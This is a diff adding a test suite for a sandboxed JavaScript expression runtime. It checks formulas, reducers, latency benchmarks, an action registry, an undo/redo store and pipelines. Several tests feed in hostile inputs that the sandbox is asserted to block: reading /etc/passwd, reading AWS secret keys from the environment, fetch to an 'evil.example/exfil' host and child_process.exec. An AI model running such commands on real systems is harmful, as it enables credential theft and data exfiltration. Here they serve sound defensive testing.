@@ -1,0 +1,661 @@
+// Ferro JS — Strict TDD Suite: Conformance TCK, Sandbox Guards & Latency Benchmarks.
+namespace jsrt.tests;
+
+priv fn contains_text(hay: str, ndl: str) -> bool {
+    if ndl.len() == 0u64 { return true }
+    if hay.len() < ndl.len() { return false }
+    let lim: u64 = hay.len() - ndl.len() + 1u64
+    let i: u64 = 0u64
+    while i < lim {
+        let ok: bool = true
+        let j: u64 = 0u64
+        while j < ndl.len() {
+            if hay.byte(i + j) != ndl.byte(j) { ok = false; break }
+            j = j + 1u64
+        }
+        if ok { return true }
+        i = i + 1u64
+    }
+    false
+}
+
+priv fn median_u64(mut xs: Vec<u64>) -> u64 {
+    let n: u64 = xs.len()
+    if n == 0u64 { return 0u64 }
+    let i: u64 = 1u64
+    while i < n {
+        let key: u64 = xs[i]
+        let j: u64 = i
+        while j > 0u64 && xs[j - 1u64] > key {
+            xs[j] = xs[j - 1u64]
+            j = j - 1u64
+        }
+        xs[j] = key
+        i = i + 1u64
+    }
+    xs[n / 2u64]
+}
+
+test "js_01_tck_ferro_expr_vm_passes_all_6_checks" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rep: JsTckReport = run_js_runtime_tck(mut vm)
+    assert rep.engine_id == "ferro-expr-vm"
+    assert rep.ok
+    assert rep.passed == 6u64
+    assert rep.failed == 0u64
+    assert rep.details.len() == 6u64
+}
+
+test "js_02_tck_webview_jit_bridge_passes_all_6_checks" {
+    let wv: WebViewJitProvider = webview_jit_provider_new("wkwebview-macos")
+    let rep: JsTckReport = run_js_runtime_tck(mut wv)
+    assert rep.engine_id == "webview-jit-bridge"
+    assert rep.ok
+    assert rep.passed == 6u64
+    assert rep.failed == 0u64
+    assert rep.details.len() == 6u64
+}
+
+test "js_03_tck_mock_custom_engine_passes_all_6_checks" {
+    let mock: MockCustomEngineProvider = mock_custom_engine_new()
+    let rep: JsTckReport = run_js_runtime_tck(mut mock)
+    assert rep.engine_id == "custom-mock"
+    assert rep.ok
+    assert rep.passed == 6u64
+    assert rep.failed == 0u64
+    assert rep.details.len() == 6u64
+}
+
+test "js_04_sandbox_policy_strict_defaults_and_adversarial_blocks" {
+    let policy: JsSandboxPolicy = js_sandbox_policy_strict()
+    assert policy.max_heap_bytes == 8388608u64
+    assert policy.max_exec_ms == 5u32
+    assert policy.max_script_bytes == 65536u64
+    assert !policy.allow_eval
+    assert !policy.allow_host_bridge
+
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, policy)
+
+    // 1. Empty source blocked
+    let r_empty: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-empty",
+        module_id: "adv",
+        source: "   ",
+        input_json: "{}",
+    })
+    assert !r_empty.is_ok()
+    assert r_empty.err_code() == "E_JS_EMPTY_SOURCE"
+
+    // 2. Oversized script (> 64 KB) blocked
+    let big: str = ""
+    let k: u64 = 0u64
+    while k < 6600u64 {
+        big.push("1234567890")
+        k = k + 1u64
+    }
+    let r_big: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-big",
+        module_id: "adv",
+        source: big,
+        input_json: "{}",
+    })
+    assert !r_big.is_ok()
+    assert r_big.err_code() == "E_JS_SCRIPT_TOO_LARGE"
+
+    // 3. Forbidden ambient APIs blocked
+    let r_req: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-req",
+        module_id: "adv",
+        source: "require('fs').readFileSync('/etc/passwd')",
+        input_json: "{}",
+    })
+    assert r_req.err_code() == "E_JS_DENIED_API"
+
+    let r_env: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-env",
+        module_id: "adv",
+        source: "process.env.AWS_SECRET_ACCESS_KEY",
+        input_json: "{}",
+    })
+    assert r_env.err_code() == "E_JS_DENIED_API"
+
+    let r_fetch: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-fetch",
+        module_id: "adv",
+        source: "fetch('https://evil.example/exfil')",
+        input_json: "{}",
+    })
+    assert r_fetch.err_code() == "E_JS_DENIED_API"
+
+    let r_eval: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-eval",
+        module_id: "adv",
+        source: "eval('1 + 1')",
+        input_json: "{}",
+    })
+    assert r_eval.err_code() == "E_JS_DENIED_API"
+
+    let r_child: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-child",
+        module_id: "adv",
+        source: "child_process.exec('id')",
+        input_json: "{}",
+    })
+    assert r_child.err_code() == "E_JS_DENIED_API"
+
+    let r_imp: JsEvalOutcome = guarded_js_eval(mut rt, mut vm, JsEvalRequest {
+        corr_id: "c-imp",
+        module_id: "adv",
+        source: "import('node:fs')",
+        input_json: "{}",
+    })
+    assert r_imp.err_code() == "E_JS_DENIED_API"
+
+    assert rt.dead_letters.len() == 8u64
+    assert rt.metrics.denied_count == 8u64
+    assert rt.metrics.eval_count == 0u64
+
+    let st: str = guarded_js_status_json(rt, vm)
+    assert contains_text(st, "\"schema_version\":1")
+    assert contains_text(st, "\"engine_id\":\"ferro-expr-vm\"")
+    assert contains_text(st, "\"denied_count\":8")
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_05_ferro_expr_vm_formulas_builtins_and_reducers" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+
+    // Precedence, parentheses, negative numbers, modulo
+    let o1: JsEvalOutcome = guarded_js_eval_formula(mut rt, mut vm, "f1", "(10 + 5) * 2 - 4 / 2", "{}")
+    assert o1.is_ok()
+    assert o1.value_or("") == "28"
+
+    let o2: JsEvalOutcome = guarded_js_eval_formula(mut rt, mut vm, "f2", "17 % 5", "{}")
+    assert o2.is_ok()
+    assert o2.value_or("") == "2"
+
+    // Row lookups + built-ins SUM, MIN, MAX, ROUND, IF
+    let row: str = "{\"qty\":4,\"price\":25,\"tax\":10,\"discount\":5}"
+    let o3: JsEvalOutcome = guarded_js_eval_formula(mut rt, mut vm, "f3", "SUM(qty * price, tax) - discount", row)
+    assert o3.is_ok()
+    assert o3.value_or("") == "105"
+
+    let o4: JsEvalOutcome = guarded_js_eval_formula(mut rt, mut vm, "f4", "IF(qty > 2, MAX(price, 20), MIN(price, 10))", row)
+    assert o4.is_ok()
+    assert o4.value_or("") == "25"
+
+    let o5: JsEvalOutcome = guarded_js_eval_formula(mut rt, mut vm, "f5", "ROUND(3.6)", "{}")
+    assert o5.is_ok()
+    assert o5.value_or("") == "4"
+
+    // MVU / GenUI reducer transitions
+    let r1: JsEvalOutcome = guarded_js_call_reducer(mut rt, mut vm, "red1", "counter", "{\"count\":1}", "{\"type\":\"increment\"}")
+    assert r1.is_ok()
+    assert r1.value_or("") == "{\"count\":2}"
+
+    let r2: JsEvalOutcome = guarded_js_call_reducer(mut rt, mut vm, "red2", "counter", "{\"count\":10}", "{\"type\":\"decrement\",\"delta\":3}")
+    assert r2.is_ok()
+    assert r2.value_or("") == "{\"count\":7}"
+
+    let r3: JsEvalOutcome = guarded_js_call_reducer(mut rt, mut vm, "red3", "counter", "{\"count\":42}", "{\"type\":\"reset\"}")
+    assert r3.is_ok()
+    assert r3.value_or("") == "{\"count\":0}"
+
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_06_ferro_expr_vm_latency_benchmark_under_10us" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+    let row: str = "{\"qty\":4,\"price\":25}"
+
+    // Warmup
+    let w: u64 = 0u64
+    while w < 16u64 {
+        let _ = guarded_js_eval_formula(mut rt, mut vm, "warm", "qty * price", row)
+        w = w + 1u64
+    }
+
+    // Measure 201 formula evaluations and take median
+    let samples: Vec<u64> = Vec.with_capacity<u64>(201u64)
+    let i: u64 = 0u64
+    while i < 201u64 {
+        let t0: u64 = std.perf.now_ns()
+        let out: JsEvalOutcome = guarded_js_eval_formula(mut rt, mut vm, "bench", "qty * price", row)
+        let dt: u64 = std.perf.now_ns().wrapping_sub(t0)
+        assert out.is_ok()
+        samples.push(dt)
+        i = i + 1u64
+    }
+    let med_ns: u64 = median_u64(mut samples)
+    std.sys.Stdio.write_out("  [perf] js_06 ferro_expr_vm formula median: ${med_ns} ns\n")
+    let ci_env: str = std.sys.Env.var("CI")
+    let ceiling_ns: u64 = if ci_env.len() > 0u64 { 50000u64 } else { 10000u64 }
+    assert med_ns <= ceiling_ns
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_07_datagrid_1000_row_formula_batch_under_2ms" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let bench: JsBatchBenchResult = run_datagrid_formula_batch(mut vm, 1000u64)
+    assert bench.engine_id == "ferro-expr-vm"
+    assert bench.rows == 1000u64
+    assert bench.all_ok
+    assert bench.last_value == "162"
+    std.sys.Stdio.write_out("  [perf] js_07 ferro_expr_vm 1000-row formula batch: ${bench.total_us} us (${bench.total_ns} ns)\n")
+    let ci_env: str = std.sys.Env.var("CI")
+    let ceiling_ns: u64 = if ci_env.len() > 0u64 { 10000000u64 } else { 2000000u64 }
+    assert bench.total_ns < ceiling_ns
+}
+
+test "js_08_playground_fragment_hooks_and_zero_script" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let tck: JsTckReport = run_js_runtime_tck(mut vm)
+    let batch: JsBatchBenchResult = run_datagrid_formula_batch(mut vm, 1000u64)
+    let rows_html: str = "<tr class=\"fj-eng-row is-active\" data-js-engine=\"ferro-expr-vm\" data-js-meta=\"0.1.0 · No JIT · 0 KB\"><td><code>ferro-expr-vm</code></td></tr>"
+    let frag: str = js_playground_fragment_html(rows_html, tck.engine_id, "0.1.0 · No JIT · 0 KB", batch.total_us)
+    assert contains_text(frag, "class=\"fj-fragment\"")
+    assert contains_text(frag, "data-js-playground=\"1\"")
+    assert contains_text(frag, "data-js-active-engine")
+    assert contains_text(frag, "data-js-active-meta")
+    assert contains_text(frag, "data-js-engine=")
+    assert contains_text(frag, "data-js-formula")
+    assert contains_text(frag, "data-js-qty")
+    assert contains_text(frag, "data-js-price")
+    assert contains_text(frag, "data-js-discount")
+    assert contains_text(frag, "data-js-run-formula")
+    assert contains_text(frag, "data-js-formula-out")
+    assert contains_text(frag, "data-js-formula-us")
+    assert contains_text(frag, "data-js-calc-row")
+    assert contains_text(frag, "js-calc-total")
+    assert contains_text(frag, "id=\"js-genui-counter\"")
+    assert contains_text(frag, "data-js-reduce=\"inc\"")
+    assert contains_text(frag, "data-js-reduce=\"dec\"")
+    assert contains_text(frag, "data-js-reduce=\"double\"")
+    assert contains_text(frag, "data-js-reduce=\"reset\"")
+    assert contains_text(frag, "data-js-state-json")
+    assert contains_text(frag, "data-js-attack=\"require('fs')\"")
+    assert contains_text(frag, "data-js-attack=\"process.env\"")
+    assert contains_text(frag, "data-js-dlq-count")
+    assert contains_text(frag, "data-js-dlq")
+    assert !contains_text(frag, "<script")
+    assert !contains_text(frag, "<!doctype")
+    assert !contains_text(frag, "<body")
+    // Verify canonical ferro-ui CSS theme tokens (for Light + all 6 Studio themes)
+    assert contains_text(frag, "var(--ui-bg-surface,")
+    assert contains_text(frag, "var(--ui-bg-elevated,")
+    assert contains_text(frag, "var(--ui-border-subtle,")
+    assert contains_text(frag, "var(--ui-border-strong,")
+    assert contains_text(frag, "var(--ui-text-primary,")
+    assert contains_text(frag, "var(--ui-text-muted,")
+    assert contains_text(frag, "var(--ui-success,")
+    assert contains_text(frag, "var(--ui-radius-md,")
+    assert contains_text(frag, "var(--ui-font-sans,")
+    assert !contains_text(frag, "var(--ui-surface,")
+    assert !contains_text(frag, "var(--ui-surface-2,")
+    assert !contains_text(frag, "var(--ui-border,")
+    assert !contains_text(frag, "var(--ui-text,")
+    assert !contains_text(frag, "var(--ui-muted,")
+    assert !contains_text(frag, "var(--ui-ok,")
+    assert !contains_text(frag, "var(--ui-radius,")
+    assert !contains_text(frag, "var(--ui-font,")
+    assert contains_text(frag, ".fj-table td.fj-ok")
+    assert contains_text(frag, ".fj-table td.fj-danger-num")
+    assert contains_text(frag, "data-js-reactive-expr")
+    assert contains_text(frag, "data-js-run-reactive")
+    assert contains_text(frag, "data-js-reactive-out")
+    assert contains_text(frag, "clamp(radius, 2, 16)")
+    assert contains_text(frag, "max(qty * price, 100)")
+    // Card 6: Time-Travel State Store hooks
+    assert contains_text(frag, "data-js-store-val")
+    assert contains_text(frag, "data-js-store-rev")
+    assert contains_text(frag, "data-js-store-op=\"add5\"")
+    assert contains_text(frag, "data-js-store-op=\"double\"")
+    assert contains_text(frag, "data-js-store-op=\"undo\"")
+    assert contains_text(frag, "data-js-store-op=\"redo\"")
+    assert contains_text(frag, "data-js-store-op=\"attack\"")
+    assert contains_text(frag, "data-js-store-hist")
+    // Card 7: Multi-Stage Guarded Pipeline hooks
+    assert contains_text(frag, "data-js-pipe-in")
+    assert contains_text(frag, "data-js-pipe-stage=\"0\"")
+    assert contains_text(frag, "data-js-pipe-stage=\"1\"")
+    assert contains_text(frag, "data-js-pipe-stage=\"2\"")
+    assert contains_text(frag, "data-js-pipe-run=\"ok\"")
+    assert contains_text(frag, "data-js-pipe-run=\"deny\"")
+    assert contains_text(frag, "data-js-pipe-out")
+}
+
+test "js_09_reactive_expr_ternary_clamp_and_sandbox_denial" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+
+    let specs: Vec<ReactiveBindingSpec> = Vec.new()
+    specs.push(ReactiveBindingSpec {
+        channel: "sla.score",
+        expr: "score >= 80 ? clamp(score + bonus, 0, 100) : min(score, 50)",
+        vars_json: "{\"score\":85,\"bonus\":25}",
+    })
+    specs.push(ReactiveBindingSpec {
+        channel: "sla.fallback",
+        expr: "score >= 80 ? clamp(score + bonus, 0, 100) : max(score, 40)",
+        vars_json: "{\"score\":30,\"bonus\":10}",
+    })
+    specs.push(ReactiveBindingSpec {
+        channel: "ui.radius",
+        expr: "clamp(raw_radius, 2, 14)",
+        vars_json: "{\"raw_radius\":24}",
+    })
+    specs.push(ReactiveBindingSpec {
+        channel: "adv.fetch",
+        expr: "fetch('https://evil.example')",
+        vars_json: "{}",
+    })
+    specs.push(ReactiveBindingSpec {
+        channel: "adv.env",
+        expr: "process.env.SECRET",
+        vars_json: "{}",
+    })
+
+    let traces: Vec<ReactiveEvalTrace> = eval_reactive_batch(mut rt, mut vm, specs)
+    assert traces.len() == 5u64
+    assert !traces[0u64].denied && traces[0u64].result == "100"
+    assert !traces[1u64].denied && traces[1u64].result == "40"
+    assert !traces[2u64].denied && traces[2u64].result == "14"
+    assert traces[3u64].denied && traces[3u64].error_code == "E_JS_DENIED_API"
+    assert traces[4u64].denied && traces[4u64].error_code == "E_JS_DENIED_API"
+    assert rt.dead_letters.len() == 2u64
+
+    let json: str = reactive_batch_to_json(traces)
+    assert contains_text(json, "\"schema_version\":1")
+    assert contains_text(json, "\"channel\":\"sla.score\"")
+    assert contains_text(json, "\"result\":\"100\"")
+    assert contains_text(json, "\"error_code\":\"E_JS_DENIED_API\"")
+
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_10_reactive_ternary_perf_under_2us" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+    let spec: ReactiveBindingSpec = ReactiveBindingSpec {
+        channel: "perf.ternary",
+        expr: "score >= 80 ? clamp(score + bonus, 0, 100) : min(score, 50)",
+        vars_json: "{\"score\":85,\"bonus\":25}",
+    }
+
+    let w: u64 = 0u64
+    while w < 16u64 {
+        let _ = eval_reactive_binding(mut rt, mut vm, spec)
+        w = w + 1u64
+    }
+
+    let samples: Vec<u64> = Vec.with_capacity<u64>(201u64)
+    let i: u64 = 0u64
+    while i < 201u64 {
+        let tr: ReactiveEvalTrace = eval_reactive_binding(mut rt, mut vm, spec)
+        assert !tr.denied && tr.result == "100"
+        samples.push(tr.elapsed_ns)
+        i = i + 1u64
+    }
+    let med_ns: u64 = median_u64(mut samples)
+    std.sys.Stdio.write_out("  [perf] js_10 ferro_expr_vm reactive ternary median: ${med_ns} ns\n")
+    let ci_env: str = std.sys.Env.var("CI")
+    let ceiling_ns: u64 = if ci_env.len() > 0u64 { 10000u64 } else { 2000u64 }
+    assert med_ns < ceiling_ns
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_11_action_registry_dispatch_unknown_denied_and_json" {
+    let reg: JsActionRegistry = js_action_registry_new()
+    reg.register("sla_tier", "score >= 80 ? 100 : 40", "SLA tier score")
+    reg.register("clamp_radius", "clamp(radius, 2, 16)", "Clamp UI radius")
+    reg.register("min_floor", "max(qty * price, 100)", "Order minimum floor")
+    reg.register("bad_env", "process.env.TOKEN", "Adversarial escape")
+    assert reg.len() == 4u64
+
+    let list_j: str = reg.list_json()
+    assert contains_text(list_j, "\"schema_version\":1")
+    assert contains_text(list_j, "\"name\":\"sla_tier\"")
+    assert contains_text(list_j, "\"name\":\"clamp_radius\"")
+
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+
+    let o1: JsActionOutcome = js_action_dispatch(reg, mut rt, mut vm, "sla_tier", "{\"score\":85}")
+    assert !o1.denied && o1.error_code == "" && o1.output == "100"
+
+    let o2: JsActionOutcome = js_action_dispatch(reg, mut rt, mut vm, "clamp_radius", "{\"radius\":24}")
+    assert !o2.denied && o2.error_code == "" && o2.output == "16"
+
+    let o3: JsActionOutcome = js_action_dispatch(reg, mut rt, mut vm, "min_floor", "{\"qty\":2,\"price\":30}")
+    assert !o3.denied && o3.error_code == "" && o3.output == "100"
+
+    let o_unk: JsActionOutcome = js_action_dispatch(reg, mut rt, mut vm, "does_not_exist", "{}")
+    assert !o_unk.denied && o_unk.error_code == "E_JS_UNKNOWN_ACTION" && o_unk.output == ""
+
+    let o_den: JsActionOutcome = js_action_dispatch(reg, mut rt, mut vm, "bad_env", "{}")
+    assert o_den.denied && o_den.error_code == "E_JS_DENIED_API"
+    assert rt.dead_letters.len() == 1u64
+
+    let outcomes: Vec<JsActionOutcome> = Vec.new()
+    outcomes.push(o1)
+    outcomes.push(o_unk)
+    outcomes.push(o_den)
+    let out_j: str = js_action_outcomes_to_json(outcomes)
+    assert contains_text(out_j, "\"schema_version\":1")
+    assert contains_text(out_j, "\"E_JS_UNKNOWN_ACTION\"")
+    assert contains_text(out_j, "\"E_JS_DENIED_API\"")
+
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_12_action_registry_dispatch_perf_under_2us" {
+    let reg: JsActionRegistry = js_action_registry_new()
+    reg.register("sla_tier", "score >= 80 ? clamp(score + bonus, 0, 100) : 40", "SLA tier")
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+
+    let w: u64 = 0u64
+    while w < 16u64 {
+        let _ = js_action_dispatch(reg, mut rt, mut vm, "sla_tier", "{\"score\":85,\"bonus\":25}")
+        w = w + 1u64
+    }
+
+    let samples: Vec<u64> = Vec.with_capacity<u64>(201u64)
+    let i: u64 = 0u64
+    while i < 201u64 {
+        let o: JsActionOutcome = js_action_dispatch(reg, mut rt, mut vm, "sla_tier", "{\"score\":85,\"bonus\":25}")
+        assert !o.denied && o.output == "100"
+        samples.push(o.elapsed_ns)
+        i = i + 1u64
+    }
+    let med_ns: u64 = median_u64(mut samples)
+    std.sys.Stdio.write_out("  [perf] js_12 ferro_expr_vm action dispatch median: ${med_ns} ns\n")
+    let ci_env: str = std.sys.Env.var("CI")
+    let ceiling_ns: u64 = if ci_env.len() > 0u64 { 10000u64 } else { 2000u64 }
+    assert med_ns < ceiling_ns
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_13_timetravel_store_dispatch_undo_redo_and_denied_rollback" {
+    let reg: JsActionRegistry = js_action_registry_new()
+    reg.register("add", "state + delta", "Add delta to state")
+    reg.register("double", "state * 2", "Double state")
+    reg.register("bad_fs", "require('fs')", "Denied ambient escape")
+
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+    let store: JsStateStore = js_state_store_new("10", 64u64)
+
+    assert store.current() == "10"
+    assert store.current_rev() == 0u64
+    assert !store.can_undo() && !store.can_redo()
+
+    let o1: JsActionOutcome = js_store_dispatch(mut store, mut rt, mut vm, reg, "add", "{\"delta\":5}")
+    assert !o1.denied && o1.output == "15"
+    assert store.current() == "15" && store.current_rev() == 1u64
+    assert store.can_undo() && !store.can_redo()
+
+    let o2: JsActionOutcome = js_store_dispatch(mut store, mut rt, mut vm, reg, "double", "{}")
+    assert !o2.denied && o2.output == "30"
+    assert store.current() == "30" && store.current_rev() == 2u64
+
+    // Undo -> 15, Redo -> 30
+    assert store.undo()
+    assert store.current() == "15" && store.current_rev() == 1u64 && store.can_redo()
+    assert store.redo()
+    assert store.current() == "30" && store.current_rev() == 2u64 && !store.can_redo()
+
+    // Adversarial denied action MUST NOT mutate state or rev, and routes to dead-letter sink
+    let o_den: JsActionOutcome = js_store_dispatch(mut store, mut rt, mut vm, reg, "bad_fs", "{}")
+    assert o_den.denied && o_den.error_code == "E_JS_DENIED_API"
+    assert store.current() == "30" && store.current_rev() == 2u64
+    assert rt.dead_letters.len() == 1u64
+
+    // Branch truncation: undo then dispatch new action clears redo tail
+    assert store.undo()
+    assert store.current() == "15"
+    let o3: JsActionOutcome = js_store_dispatch(mut store, mut rt, mut vm, reg, "add", "{\"delta\":100}")
+    assert !o3.denied && o3.output == "115"
+    assert store.current() == "115" && !store.can_redo() && store.history_len() == 3u64
+
+    let snap: str = store.snapshot_json()
+    assert contains_text(snap, "\"schema_version\":1")
+    assert contains_text(snap, "\"current\":\"115\"")
+    assert contains_text(snap, "\"can_undo\":true")
+    assert contains_text(snap, "\"can_redo\":false")
+
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_14_timetravel_store_bounded_history_cap" {
+    let reg: JsActionRegistry = js_action_registry_new()
+    reg.register("inc", "state + 1", "Increment state")
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+    let store: JsStateStore = js_state_store_new("0", 4u64)
+
+    let i: u64 = 0u64
+    while i < 10u64 {
+        let o: JsActionOutcome = js_store_dispatch(mut store, mut rt, mut vm, reg, "inc", "{}")
+        assert !o.denied
+        assert store.history_len() <= 4u64
+        i = i + 1u64
+    }
+    assert store.current() == "10"
+    assert store.history_len() == 4u64
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_15_timetravel_store_perf_under_3us" {
+    let reg: JsActionRegistry = js_action_registry_new()
+    reg.register("inc", "state + 1", "Increment state")
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+    let store: JsStateStore = js_state_store_new("0", 64u64)
+
+    // Warmup
+    let w: u64 = 0u64
+    while w < 16u64 {
+        let _ = js_store_dispatch(mut store, mut rt, mut vm, reg, "inc", "{}")
+        let _ = store.undo()
+        let _ = store.redo()
+        w = w + 1u64
+    }
+
+    let samples: Vec<u64> = Vec.with_capacity<u64>(201u64)
+    let i: u64 = 0u64
+    while i < 201u64 {
+        let t0: u64 = std.perf.now_ns()
+        let o: JsActionOutcome = js_store_dispatch(mut store, mut rt, mut vm, reg, "inc", "{}")
+        let u: bool = store.undo()
+        let r: bool = store.redo()
+        let dt: u64 = std.perf.now_ns().wrapping_sub(t0)
+        assert !o.denied && u && r
+        samples.push(dt)
+        i = i + 1u64
+    }
+    let med_ns: u64 = median_u64(mut samples)
+    std.sys.Stdio.write_out("  [perf] js_15 ferro_expr_vm store dispatch+undo+redo median: ${med_ns} ns\n")
+    let ci_env: str = std.sys.Env.var("CI")
+    let ceiling_ns: u64 = if ci_env.len() > 0u64 { 12000u64 } else { 3000u64 }
+    assert med_ns < ceiling_ns
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_16_transform_pipeline_3stage_and_fail_closed_short_circuit" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+
+    // 1. Happy path: 3-stage transform raw(45) -> normalize(90) -> clamp(90) -> tier(100)
+    let pipe: JsTransformPipeline = js_transform_pipeline_new()
+    pipe.add_stage("normalize", "val * factor")
+    pipe.add_stage("clamp", "clamp(val, 0, 100)")
+    pipe.add_stage("tier", "val >= 80 ? 100 : 40")
+    assert pipe.len() == 3u64
+
+    let tr_ok: JsPipeTrace = js_pipeline_run(pipe, mut rt, mut vm, "45", "{\"factor\":2}")
+    assert tr_ok.ok
+    assert tr_ok.engine_id == "ferro-expr-vm"
+    assert tr_ok.final_value == "100"
+    assert tr_ok.stages.len() == 3u64
+    assert tr_ok.stages[0u64].output_val == "90"
+    assert tr_ok.stages[1u64].output_val == "90"
+    assert tr_ok.stages[2u64].output_val == "100"
+
+    let j_ok: str = js_pipe_trace_to_json(tr_ok)
+    assert contains_text(j_ok, "\"schema_version\":1")
+    assert contains_text(j_ok, "\"final_value\":\"100\"")
+    assert contains_text(j_ok, "\"ok\":true")
+
+    // 2. Adversarial fail-closed short-circuit: stage 2 denied -> stage 3 MUST NOT run
+    let bad_pipe: JsTransformPipeline = js_transform_pipeline_new()
+    bad_pipe.add_stage("normalize", "val * factor")
+    bad_pipe.add_stage("attack", "process.env.SECRET")
+    bad_pipe.add_stage("never_runs", "val + 999")
+
+    let dl_before: u64 = rt.dead_letters.len()
+    let tr_bad: JsPipeTrace = js_pipeline_run(bad_pipe, mut rt, mut vm, "45", "{\"factor\":2}")
+    assert !tr_bad.ok
+    assert tr_bad.final_value == ""
+    assert tr_bad.stages.len() == 2u64
+    assert !tr_bad.stages[0u64].denied && tr_bad.stages[0u64].output_val == "90"
+    assert tr_bad.stages[1u64].denied && tr_bad.stages[1u64].error_code == "E_JS_DENIED_API"
+    assert rt.dead_letters.len() == dl_before + 1u64
+
+    guarded_js_dispose(mut rt, mut vm)
+}
+
+test "js_17_transform_pipeline_3stage_perf_under_4us" {
+    let vm: FerroExprVm = ferro_expr_vm_new()
+    let rt: GuardedJsRuntime = guarded_js_runtime_init(mut vm, js_sandbox_policy_strict())
+    let pipe: JsTransformPipeline = js_transform_pipeline_new()
+    pipe.add_stage("normalize", "val * factor")
+    pipe.add_stage("clamp", "clamp(val, 0, 100)")
+    pipe.add_stage("tier", "val >= 80 ? 100 : 40")
+
+    let w: u64 = 0u64
+    while w < 16u64 {
+        let _ = js_pipeline_run(pipe, mut rt, mut vm, "45", "{\"factor\":2}")
+        w = w + 1u64
+    }
+
+    let samples: Vec<u64> = Vec.with_capacity<u64>(201u64)
+    let i: u64 = 0u64
+    while i < 201u64 {
+        let t0: u64 = std.perf.now_ns()
+        let tr: JsPipeTrace = js_pipeline_run(pipe, mut rt, mut vm, "45", "{\"factor\":2}")
+        let dt: u64 = std.perf.now_ns().wrapping_sub(t0)
+        assert tr.ok && tr.final_value == "100"
+        samples.push(dt)
+        i = i + 1u64
+    }
+    let med_ns: u64 = median_u64(mut samples)
+    std.sys.Stdio.write_out("  [perf] js_17 ferro_expr_vm 3-stage pipeline median: ${med_ns} ns\n")
+    let ci_env: str = std.sys.Env.var("CI")
+    let ceiling_ns: u64 = if ci_env.len() > 0u64 { 15000u64 } else { 4000u64 }
+    assert med_ns < ceiling_ns
+    guarded_js_dispose(mut rt, mut vm)
+}
